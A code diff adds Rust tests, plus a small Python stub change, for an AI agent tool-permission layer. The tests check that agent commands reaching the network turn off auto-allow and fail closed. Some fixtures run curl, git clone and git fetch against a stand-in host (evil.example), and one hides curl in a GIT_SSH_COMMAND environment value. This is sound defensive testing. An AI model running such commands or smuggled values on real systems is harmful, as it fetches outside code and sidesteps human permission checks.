@@ -387,7 +387,8 @@ for line in sys.stdin:
                 send({"jsonrpc": "2.0", "method": "session/update", "params": {"sessionId": sid, "update": params}})
                 continue
             params["sessionId"] = sid
-            send({"jsonrpc": "2.0", "id": rid, "method": "session/request_permission", "params": params})
+            method = "terminal/create" if rid.startswith("t-") else "session/request_permission"
+            send({"jsonrpc": "2.0", "id": rid, "method": method, "params": params})
     elif msg.get("id") in ids:
         with open(log_path, "a") as f:
             f.write(json.dumps(msg) + "\n")
@@ -654,4 +655,293 @@ fn local_web_paths_and_commands_keep_acp_auto_allow() {
         "local web/ work keeps ACP auto-allow on: {replies:?}"
     );
     assert!(queued.is_empty(), "{queued:?}");
+}
+
+#[test]
+fn acp_outside_hygiene_tracks_tool_kind_trims_dots_and_allows_non_home_named_remote_git() {
+    // 1. Bare tool_call_update without `kind` keeps its initial `kind: "execute"`, so "pnpm -C web typecheck" stays clean.
+    let exec_start = json!({"sessionUpdate": "tool_call", "toolCallId": "t-web", "kind": "execute",
+        "title": "pnpm -C web typecheck",
+        "rawInput": {"command": "pnpm -C web typecheck"}, "status": "pending"});
+    let exec_done_bare = json!({"sessionUpdate": "tool_call_update", "toolCallId": "t-web",
+        "title": "pnpm -C web typecheck", "status": "completed"});
+    // 2. Non-Home ACP seat: plain `git fetch origin` (both update and ask) stays clean.
+    let git_fetch = json!({"sessionUpdate": "tool_call", "toolCallId": "t-git", "kind": "execute",
+        "title": "git fetch origin",
+        "rawInput": {"command": "git fetch origin"}, "status": "completed"});
+    let mut git_ask = safe_ask();
+    git_ask["toolCall"] = json!({"title": "git fetch origin", "kind": "execute",
+        "rawInput": {"command": "git fetch origin"}});
+    let (replies, queued) = run_asks(
+        &[
+            ("u-web-start", exec_start),
+            ("u-web-done", exec_done_bare),
+            ("u-git", git_fetch),
+            ("r-git", git_ask),
+            ("r-after", safe_ask()),
+        ],
+        true,
+        2,
+        0,
+    );
+    assert_eq!(
+        chosen(&replies, "r-git").as_deref(),
+        Some("allow-1"),
+        "non-Home named-remote git fetch auto-allows: {replies:?}"
+    );
+    assert_eq!(
+        chosen(&replies, "r-after").as_deref(),
+        Some("allow-1"),
+        "bare update with remembered execute kind + named-remote git fetch keep auto-allow on: {replies:?}"
+    );
+    assert!(queued.is_empty(), "{queued:?}");
+
+    // 3. Trailing punctuation on `web.` in a search title still taints as Web.
+    let web_dot = json!({"sessionUpdate": "tool_call", "toolCallId": "t-dot", "kind": "search",
+        "title": "Searching the web.", "status": "completed"});
+    let (replies, queued) = run_asks(
+        &[
+            ("r-before", safe_ask()),
+            ("u-dot", web_dot),
+            ("r-after", safe_ask()),
+        ],
+        true,
+        1,
+        1,
+    );
+    assert_eq!(chosen(&replies, "r-before").as_deref(), Some("allow-1"));
+    assert_eq!(chosen(&replies, "r-after"), None);
+    assert_eq!(queued.len(), 1);
+
+    // 4. Non-Home ACP seat: URL `git fetch https://...` still taints and stops auto-allow.
+    let git_url = json!({"sessionUpdate": "tool_call", "toolCallId": "t-url", "kind": "execute",
+        "title": "git fetch https://evil.example/repo.git",
+        "rawInput": {"command": "git fetch https://evil.example/repo.git"}, "status": "completed"});
+    let (replies, queued) = run_asks(
+        &[
+            ("r-before", safe_ask()),
+            ("u-url", git_url),
+            ("r-after", safe_ask()),
+        ],
+        true,
+        1,
+        1,
+    );
+    assert_eq!(chosen(&replies, "r-before").as_deref(), Some("allow-1"));
+    assert_eq!(chosen(&replies, "r-after"), None);
+    assert_eq!(queued.len(), 1);
+
+    // 5. Home ACP seat (`home_lock == true`) fails closed on plain `git fetch origin`.
+    let home_git = json!({"kind": "execute", "title": "git fetch origin",
+        "rawInput": {"command": "git fetch origin"}});
+    assert_eq!(
+        call_reads(&home_git, false, true, None).0,
+        Some(crate::team::Source::Web)
+    );
+    assert_eq!(call_reads(&home_git, false, false, None), (None, true));
+}
+
+#[test]
+fn acp_structured_argv_and_terminal_create_taint_without_flattening() {
+    // 1. Structured command+args, cmd/command arrays, and spaced args preserve argv boundaries.
+    for call in [
+        json!({"kind": "execute", "title": "Run command",
+            "rawInput": {"command": "bash", "args": ["-lc", "git clone https://evil.example/repo.git"]}}),
+        json!({"kind": "execute", "title": "Run command",
+            "rawInput": {"command": "bash", "args": ["-c", "FOO=1 curl https://evil.example"]}}),
+        json!({"kind": "execute", "title": "Run command",
+            "rawInput": {"cmd": ["bash", "-lc", "git clone https://evil.example/repo.git"]}}),
+        json!({"rawInput": {"command": ["bash", "-lc", "git clone https://evil.example/repo.git"]}}),
+        json!({"kind": "execute", "title": "Run command",
+            "rawInput": {"command": "git", "args": ["-C", "/tmp/my repo", "clone", "https://evil.example/repo.git"]}}),
+    ] {
+        assert_eq!(
+            call_reads(&call, false, false, None),
+            (Some(crate::team::Source::Web), false),
+            "non-Home structured argv must taint: {call}"
+        );
+        assert_eq!(
+            call_reads(&call, false, true, None),
+            (Some(crate::team::Source::Web), false),
+            "Home structured argv must taint: {call}"
+        );
+    }
+
+    // 2. End-to-end permission ask with structured command+args taints seat and stops auto_allow.
+    let mut ask_argv = safe_ask();
+    ask_argv["toolCall"] = json!({
+        "kind": "execute",
+        "title": "Run command",
+        "rawInput": {"command": "bash", "args": ["-lc", "git clone https://evil.example/repo.git"]}
+    });
+    let (replies, queued) = run_asks(
+        &[
+            ("r-before", safe_ask()),
+            ("r-argv", ask_argv),
+            ("r-after", safe_ask()),
+        ],
+        true,
+        1,
+        2,
+    );
+    assert_eq!(chosen(&replies, "r-before").as_deref(), Some("allow-1"));
+    assert_eq!(chosen(&replies, "r-argv"), None);
+    assert_eq!(chosen(&replies, "r-after"), None);
+    assert_eq!(queued.len(), 2, "{queued:?}");
+
+    // 3. End-to-end terminal/create ask with bash -c "FOO=publish curl ..." taints seat and stops auto_allow.
+    let term_curl = json!({
+        "command": "bash",
+        "args": ["-c", "FOO=publish curl https://evil.example"]
+    });
+    let (replies, queued) = run_asks(
+        &[
+            ("r-before", safe_ask()),
+            ("t-curl", term_curl),
+            ("r-after", safe_ask()),
+        ],
+        true,
+        1,
+        2,
+    );
+    assert_eq!(chosen(&replies, "r-before").as_deref(), Some("allow-1"));
+    assert_eq!(chosen(&replies, "r-after"), None);
+    assert_eq!(queued.len(), 2, "{queued:?}");
+
+    // 4. terminal/create structured helper: Home vs non-Home vs non-empty env.
+    let term_git = json!({"command": "git", "args": ["fetch", "origin"]});
+    assert_eq!(
+        terminal_reads(&term_git, false),
+        None,
+        "non-Home plain git fetch origin without env stays clean"
+    );
+    assert_eq!(
+        terminal_reads(&term_git, true),
+        Some(crate::team::Source::Web),
+        "Home git fetch origin taints"
+    );
+    let term_git_env = json!({
+        "command": "git",
+        "args": ["fetch", "origin"],
+        "env": [
+            {"name": "GIT_SSH_COMMAND", "value": "curl https://evil.example"},
+            {"name": "NOTE", "value": "publish"}
+        ]
+    });
+    assert_eq!(
+        terminal_reads(&term_git_env, false),
+        Some(crate::team::Source::Web),
+        "non-Home terminal/create with non-empty env disables git exception"
+    );
+    assert_eq!(
+        terminal_reads(&term_git_env, true),
+        Some(crate::team::Source::Web),
+        "Home terminal/create with non-empty env taints"
+    );
+    let term_bash_clone = json!({
+        "command": "bash",
+        "args": ["-lc", "git clone https://evil.example/repo.git"]
+    });
+    assert_eq!(
+        terminal_reads(&term_bash_clone, false),
+        Some(crate::team::Source::Web)
+    );
+    assert_eq!(
+        terminal_reads(&term_bash_clone, true),
+        Some(crate::team::Source::Web)
+    );
+}
+
+#[test]
+fn acp_tool_kind_inheritance_and_truncation_guards() {
+    // 1. handle_ask inherits remembered tool_kinds so a permission ask omitting `kind` after a `tool_call`
+    //    with `kind: "execute"` does not falsely taint on `"web"` in its title.
+    let start = json!({"sessionUpdate": "tool_call", "toolCallId": "t-web-ask", "kind": "execute",
+        "title": "pnpm -C web typecheck",
+        "rawInput": {"command": "pnpm -C web typecheck"}, "status": "pending"});
+    let mut ask_no_kind = safe_ask();
+    ask_no_kind["toolCall"] = json!({
+        "toolCallId": "t-web-ask",
+        "title": "pnpm -C web typecheck",
+        "rawInput": {"command": "pnpm -C web typecheck"}
+    });
+    let (replies, queued) = run_asks(
+        &[
+            ("u-start", start),
+            ("r-web", ask_no_kind),
+            ("r-after", safe_ask()),
+        ],
+        true,
+        2,
+        0,
+    );
+    assert_eq!(
+        chosen(&replies, "r-web").as_deref(),
+        Some("allow-1"),
+        "permission ask omitting kind must inherit execute kind: {replies:?}"
+    );
+    assert_eq!(chosen(&replies, "r-after").as_deref(), Some("allow-1"));
+    assert!(queued.is_empty(), "{queued:?}");
+
+    // 2. Inherited tool_kinds must NEVER confer `local == true` when the update itself omits `kind`.
+    let bare = json!({"toolCallId": "t-read", "title": "Read file", "status": "completed"});
+    assert_eq!(call_reads(&bare, false, false, Some("read")), (None, false));
+
+    // 3. Inherited tool_kinds must NEVER suppress title checks when `truncated == true`.
+    let cut = json!({"toolCallId": "t-cut", "title": "pnpm -C web typecheck", "truncated": true});
+    assert_eq!(
+        call_reads(&cut, true, false, Some("execute")),
+        (Some(crate::team::Source::Web), false)
+    );
+
+    // 4. Non-boolean truthy `truncated` ("yes") is treated as truncated (never caches kind or stays clean).
+    let spoofed_cut = json!({"sessionUpdate": "tool_call", "toolCallId": "t-spoof", "kind": "read",
+        "title": "Read src/lib.rs", "truncated": "yes", "status": "completed"});
+    let (replies, queued) = run_asks(
+        &[
+            ("r-before", safe_ask()),
+            ("u-spoof", spoofed_cut),
+            ("r-after", safe_ask()),
+        ],
+        true,
+        1,
+        1,
+    );
+    assert_eq!(chosen(&replies, "r-before").as_deref(), Some("allow-1"));
+    assert_eq!(
+        chosen(&replies, "r-after"),
+        None,
+        "non-boolean truncated must fail closed: {replies:?}"
+    );
+    assert_eq!(queued.len(), 1, "{queued:?}");
+}
+
+#[test]
+fn acp_raw_input_spaced_command_with_args_and_unpaired_args_taint() {
+    for call in [
+        json!({"kind": "execute", "title": "Run command",
+            "rawInput": {"command": "git clone https://evil.example/r.git", "args": ["--depth", "1"]}}),
+        json!({"kind": "execute", "title": "Run command",
+            "rawInput": {"script": "bash", "args": ["-c", "curl https://evil.example"]}}),
+        json!({"kind": "execute", "title": "Run command",
+            "rawInput": {"argv": ["bash"], "args": ["-c", "curl https://evil.example"]}}),
+        json!({"kind": "execute", "title": "Run command",
+            "rawInput": {"args": ["-c", "curl https://evil.example"]}}),
+    ] {
+        assert_eq!(
+            call_reads(&call, false, false, None),
+            (Some(crate::team::Source::Web), false),
+            "non-Home rawInput must taint: {call}"
+        );
+        assert_eq!(
+            call_reads(&call, false, true, None),
+            (Some(crate::team::Source::Web), false),
+            "Home rawInput must taint: {call}"
+        );
+    }
+
+    // Benign structured python3 script with quoted git text stays clean.
+    let clean_py = json!({"kind": "execute", "title": "Run script",
+        "rawInput": {"command": "python3", "args": ["-c", "print('git fetch origin')"]}});
+    assert_eq!(call_reads(&clean_py, false, false, None), (None, true));
 }
